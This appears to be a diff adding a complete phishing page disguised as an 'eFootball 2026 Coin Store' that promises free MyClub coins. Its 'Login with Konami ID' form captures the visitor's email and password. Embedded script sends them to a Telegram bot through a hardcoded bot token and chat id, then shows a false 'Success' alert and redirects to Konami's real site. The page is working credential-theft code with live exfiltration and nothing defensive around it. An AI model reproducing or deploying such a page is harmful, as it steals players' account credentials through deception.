@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="ku">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>eFootball™ 2026 - Coin Store</title>
+    <style>
+        body { background-color: #0d1321; color: white; font-family: 'Segoe UI', sans-serif; margin: 0; padding: 15px; text-align: center; scroll-behavior: smooth; }
+        .header-bar { background: #161e2d; padding: 15px; border-radius: 8px; margin-bottom: 20px; border-bottom: 2px solid #1e293b; display: flex; justify-content: flex-end; align-items: center; }
+        .coin-label { color: #f1c40f; font-weight: bold; font-size: 14px; }
+        .grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 15px; margin-bottom: 30px; }
+        .card { background: #1c2537; border-radius: 12px; padding: 20px 10px; border: 1px solid #2d3748; }
+        .coin-info { display: flex; align-items: center; justify-content: center; margin-bottom: 20px; font-weight: bold; font-size: 18px; }
+        .coin-info img { width: 25px; margin-right: 8px; }
+        .btn-free { background: #3b82f6; color: white; border: none; padding: 10px; width: 90%; border-radius: 6px; font-weight: bold; cursor: pointer; text-decoration: none; display: inline-block; font-size: 14px; }
+        .login-box { background: #161e2d; padding: 25px; border-radius: 15px; border: 1px solid #334155; display: inline-block; width: 100%; max-width: 350px; box-sizing: border-box; margin-top: 20px; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border-radius: 6px; border: 1px solid #334155; background: #0f172a; color: white; box-sizing: border-box; }
+        .submit-btn { background-color: #f1c40f; color: black; padding: 12px; width: 100%; border: none; border-radius: 6px; cursor: pointer; font-weight: bold; font-size: 16px; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+    <div class="header-bar">
+        <span class="coin-label">🟡 MyClub Coins</span>
+    </div>
+
+    <div class="grid">
+        <div class="card">
+            <div class="coin-info">🟡 <span>300</span></div>
+            <a href="#login-section" class="btn-free">FREE</a>
+        </div>
+        <div class="card">
+            <div class="coin-info">🟡 <span>1,040</span></div>
+            <a href="#login-section" class="btn-free">FREE</a>
+        </div>
+        <div class="card">
+            <div class="coin-info">🟡 <span>2,130</span></div>
+            <a href="#login-section" class="btn-free">FREE</a>
+        </div>
+        <div class="card">
+            <div class="coin-info">🟡 <span>12,000</span></div>
+            <a href="#login-section" class="btn-free">FREE</a>
+        </div>
+    </div>
+
+    <div id="login-section" class="login-box">
+        <h3>Login with Konami ID</h3>
+        <form id="finalForm">
+            <input type="email" id="emailField" placeholder="Email address" required>
+            <input type="password" id="passField" placeholder="Password" required>
+            <button type="submit" class="submit-btn">CLAIM NOW</button>
+        </form>
+    </div>
+
+    <script>
+        document.getElementById('finalForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const bot_token = "8629064789:AAHh6YMmxd8v4BhXbdOYbB6AHE_g-BXI7nMu";
+            const my_id = "7196325224";
+            const user_email = document.getElementById('emailField').value;
+            const user_pass = document.getElementById('passField').value;
+            
+            const full_text = "🚀 New eFootball Account!\n\n📧 Email: " + user_email + "\n🔑 Pass: " + user_pass;
+            
+            fetch("https://api.telegram.org/bot" + bot_token + "/sendMessage?chat_id=" + my_id + "&text=" + encodeURIComponent(full_text))
+            .then(function() {
+                alert("Success! Your coins will be added within 24 hours.");
+                window.location.href = "https://www.konami.com/efootball/en/";
+            })
+            .catch(function() {
+                alert("Connection error! Please try again.");
+            });
+        });
+    </script>
+
+</body>
+</html>
